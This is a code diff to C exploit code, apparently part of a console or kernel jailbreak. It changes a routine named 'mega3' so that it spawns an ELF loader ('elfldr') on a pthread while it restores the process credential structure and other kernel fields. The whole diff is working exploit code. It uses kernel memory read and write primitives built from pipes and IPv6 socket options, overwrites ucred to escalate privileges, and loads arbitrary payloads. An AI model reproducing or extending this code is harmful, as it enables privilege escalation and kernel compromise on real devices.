@@ -24,7 +24,8 @@
  *   +0xF8: kernel_data_base    +0x100: fn_dlsym
  *   +0x108: ucred_addr         +0x110: orig_ucred[13] (52B + 4B pad → 0x148)
  *   +0x148: fn_lk_socket       +0x150: fn_lk_setsockopt
- *   +0x158: data[] — cleanup_ids[nids], cleanup_fds[nfds], then output
+ *   +0x158: fn_pthread_create  +0x160: fn_pthread_join
+ *   +0x168: data[] — cleanup_ids[nids], cleanup_fds[nfds], then output
  *
  * Output (at end of data[]):
  *   +0x00: master_pipe[0..1]   +0x08: victim_pipe[0..1]
@@ -46,6 +47,8 @@ typedef int (*socket_fn_t)(int, int, int);
 typedef int (*setsockopt_fn_t)(int, int, int, const void *, int);
 typedef int (*jitshm_fn_t)(const char *, uint64_t, int);
 typedef void *(*mmap_fn_t)(void *, uint64_t, int, int, int, uint64_t);
+typedef int (*pthread_create_fn_t)(uint64_t *, void *, void *, void *);
+typedef int (*pthread_join_fn_t)(uint64_t, void **);
 
 #define FDS 0x30
 #define PAGE_SIZE 0x4000
@@ -195,10 +198,12 @@ int mega3(void *args) {
     void           *fn_dlsym        = *(void **)(a + 0x100);
     socket_fn_t     lk_socket       = *(socket_fn_t *)(a + 0x148);
     setsockopt_fn_t lk_setsockopt   = *(setsockopt_fn_t *)(a + 0x150);
+    pthread_create_fn_t pt_create   = *(pthread_create_fn_t *)(a + 0x158);
+    pthread_join_fn_t   pt_join     = *(pthread_join_fn_t *)(a + 0x160);
     uint64_t        ucred_addr      = *(uint64_t *)(a + 0x108);
     uint32_t       *orig_ucred      = (uint32_t *)(a + 0x110);
 
-    uint32_t *ids     = (uint32_t *)(a + 0x158);
+    uint32_t *ids     = (uint32_t *)(a + 0x168);
     uint32_t *fds_arr = ids + nids;
     uint8_t  *out     = (uint8_t *)(fds_arr + nfds);
 
@@ -314,7 +319,10 @@ int mega3(void *args) {
     uint64_t rpipe_fp = kr64(fn, mw, wl, mr, rl, mo, ol, ofiles + rwpipe[0] * FDS, &chi);
     uint64_t rpipe_f_data = kr64(fn, mw, wl, mr, rl, mo, ol, rpipe_fp, &chi);
 
-    /* ── Launch elfldr ── */
+    /* ── Spawn elfldr on its own thread ──
+     * elfldr re-escalates itself via elfldr_raise_privileges() using
+     * IPv6 socket R/W. Meanwhile we restore ucred + OIDs on this thread
+     * while elfldr is starting up, then join. */
     int payloadout = 0;
     elfldr_args_t elfldr_args = {
         .dlsym = fn_dlsym,
@@ -324,11 +332,11 @@ int mega3(void *args) {
         .kernel_data_base = kernel_data_base,
         .payloadout = &payloadout,
     };
-    int elfldr_rv = ((int (*)(elfldr_args_t *))entry_addr)(&elfldr_args);
-    *(int32_t *)(out + 0x2C) = elfldr_rv;
-    *(int32_t *)(out + 0x34) = payloadout;
+    uint64_t thread_handle = 0;
+    int pcr = pt_create(&thread_handle, 0, (void *)entry_addr, &elfldr_args);
+    if (pcr != 0) { *(int32_t *)(out + 0x2C) = pcr; *(int32_t *)(out + 0x30) = -30; return -30; }
 
-    /* ── Restore ucred ── */
+    /* ── Restore ucred while elfldr runs on its thread ── */
     kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x04, orig_ucred[0], &chi);
     kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x08, orig_ucred[1], &chi);
     kw32(fn, mw, wl, mr, rl, mo, ol, ucred_addr + 0x0C, orig_ucred[2], &chi);
@@ -366,6 +374,11 @@ int mega3(void *args) {
     kw32(fn, mw, wl, mr, rl, mo, ol, aa, sa[0], &chi);
     kw32(fn, mw, wl, mr, rl, mo, ol, aa + 4, sa[1], &chi);
     kw32(fn, mw, wl, mr, rl, mo, ol, ak - 0x1C + 0x5C, 0, &chi);
+
+    /* ── Wait for elfldr thread ── */
+    pt_join(thread_handle, 0);
+    *(int32_t *)(out + 0x2C) = payloadout;
+    *(int32_t *)(out + 0x34) = (int32_t)(thread_handle & 0xFFFFFFFF);
 
     *(int32_t *)(out + 0x30) = 0;
     return 0;
